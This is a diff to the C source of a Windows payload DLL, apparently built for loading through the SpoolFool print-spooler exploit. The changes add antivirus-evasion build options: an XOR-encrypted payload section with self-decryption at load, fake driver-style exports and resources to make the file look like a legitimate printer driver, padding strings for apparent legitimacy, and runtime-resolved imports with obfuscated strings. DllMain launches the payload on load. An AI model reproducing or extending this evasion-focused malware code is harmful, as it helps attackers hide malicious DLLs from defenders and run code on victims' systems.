@@ -8,34 +8,41 @@
  * the command has finished (the SpoolFool copy-files loader frees this DLL
  * as soon as DllMain returns — the work must complete inline).
  *
- * Anti-AV layout (built by payload_build.py):
- *   .text   plaintext stub. Contains ONLY the entry point (DllMain) and the
- *           self-decryption logic. No payload strings, no payload imports.
- *   .dat2   everything else (the payload). XOR-encrypted in the on-disk file
- *           with a xorshift32 stream; the stub decrypts it in place at load,
- *           so the code keeps its linked addresses (no relocations needed).
+ * Build flavors (selected by payload_build.py with -D flags):
+ *   PAYSEC_ENCRYPTED  payload lives in the .dat2 section, XOR-encrypted on
+ *                     disk with a xorshift32 stream; the plaintext .text stub
+ *                     decrypts it in place at load (code keeps its linked
+ *                     addresses). Without this flag the payload compiles into
+ *                     plain .text (no packing signals).
+ *   PAYSEC_EXPORTS    add benign driver-style exports + version/manifest
+ *                     resources so the PE looks like a normal driver DLL.
+ *   PAYSEC_PADSTR     embed a driver-like plaintext string table (padding /
+ *                     legitimacy).
  *
- * The import table contains ONLY kernel32!LoadLibraryA / GetProcAddress /
- * VirtualProtect: every other API is resolved at runtime through
- * GetProcAddress, and every string literal in this file is XOR-encoded by the
- * build transform (SDEC) and decoded at runtime. Nothing payload-specific
- * appears in plaintext on disk.
+ * The import table contains ONLY kernel32!LoadLibraryA / GetProcAddress
+ * (VirtualProtect only in the encrypted flavor): every other API is resolved
+ * at runtime through GetProcAddress, and every string literal in this file is
+ * XOR-encoded by the build transform (SDEC) and decoded at runtime. Nothing
+ * payload-specific appears in plaintext on disk.
  *
  * Build: gcc -shared -nostdlib -fno-builtin -mno-stack-arg-probe -Os -s
- *        -o payload.dll payload.obf.c -lkernel32 -lgcc -Wl,-e,DllMain
- *        (then payload_build.py encrypts the .dat2 section + fixes the checksum)
+ *        -o payload.dll payload.obf.c [-DPAYSEC_ENCRYPTED ...] [version.o]
+ *        -lkernel32 -lgcc -Wl,-e,DllMain
  */
 #include <windows.h>
 #include <tlhelp32.h>
 
-/* Every payload function lands in the encrypted section. The stub below
- * (DllMain + DecryptSection + key stream) stays in plaintext .text and MUST
- * NOT be tagged with PAYSEC. */
+/* Section attribute for the payload code. Overridable with -DPAYSEC= (empty)
+ * to compile everything into .text instead of the encrypted .dat2 section. */
+#ifndef PAYSEC
 #define PAYSEC __attribute__((section(".dat2"), used, noinline))
+#endif
 
 /* ------------------------------------------------------------------ */
 /* Stub (.text, plaintext): entry point + in-place self-decryption     */
 /* ------------------------------------------------------------------ */
+
+#if defined(PAYSEC_ENCRYPTED)
 
 static unsigned int rng_state = 0x5EEDC0DEu;
 
@@ -94,8 +101,36 @@ static int DecryptSection(HMODULE mod)
     return 0;
 }
 
-/* Real payload entry — defined in the encrypted section. */
+#endif /* PAYSEC_ENCRYPTED */
+
+/* Real payload entry — defined in the payload section. */
 void PayloadMain(void);
+
+#if defined(PAYSEC_EXPORTS)
+/* Benign driver-style exports so the PE looks like a normal driver DLL.
+ * They are never called by the spooler on the classic/GDL vectors; they
+ * return failure codes so an accidental call is graceful. */
+__declspec(dllexport) BOOL WINAPI DrvQueryDriverInfo(DWORD dwMode, PVOID pBuffer, DWORD cbBuf, PDWORD pcbNeeded)
+{
+    (void)dwMode; (void)pBuffer; (void)cbBuf;
+    if (pcbNeeded) *pcbNeeded = 0;
+    return FALSE;
+}
+__declspec(dllexport) BOOL WINAPI DrvDeviceCapabilities(HANDLE hPrinter, PVOID pDeviceName, WORD Capability, PVOID pOutput, PVOID pDevMode)
+{
+    (void)hPrinter; (void)pDeviceName; (void)Capability; (void)pOutput; (void)pDevMode;
+    return FALSE;
+}
+__declspec(dllexport) BOOL WINAPI DrvConvertDevMode(PVOID pPrinterName, PVOID pdmIn, PVOID pdmOut, PLONG pcbNeeded, DWORD fMode)
+{
+    (void)pPrinterName; (void)pdmIn; (void)pdmOut; (void)pcbNeeded; (void)fMode;
+    return FALSE;
+}
+__declspec(dllexport) int WINAPI GetDriverInfo(void)
+{
+    return 1;
+}
+#endif /* PAYSEC_EXPORTS */
 
 BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved)
 {
@@ -103,14 +138,19 @@ BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved)
     (void)lpvReserved;
     if (fdwReason == DLL_PROCESS_ATTACH)
     {
+#if defined(PAYSEC_ENCRYPTED)
         if (DecryptSection(hinstDLL))
             PayloadMain();
+#else
+        PayloadMain();
+#endif
     }
     return TRUE;
 }
 
 /* ------------------------------------------------------------------ */
-/* Payload (.dat2, encrypted on disk)                                  */
+/* Payload (encrypted .dat2 section, or plain .text in the plain       */
+/* flavors)                                                            */
 /* ------------------------------------------------------------------ */
 
 /* Rotating decode buffers for the SDEC string transform. */
